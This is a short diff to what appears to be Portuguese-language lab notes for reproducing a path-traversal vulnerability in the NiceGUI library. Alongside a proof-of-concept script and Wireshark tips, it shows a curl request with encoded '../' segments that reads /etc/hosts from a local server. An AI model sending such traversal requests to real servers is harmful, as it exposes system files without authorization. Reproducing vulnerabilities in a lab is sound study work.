@@ -57,6 +57,7 @@ source venv-antes/bin/activate
 pip show nicegui
 python3 vulnerabilidade/poc.py
 curl --path-as-is -v "http://localhost:8080/media/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/hosts" # Ajustar o caminho caso precise
+curl --path-as-is -v "http://localhost:8080/media/exemplo.txt"
 ´´´ 
 
 Aí mostra o pacote no wireshark. Dá pra filtrar por source, porta e etc.
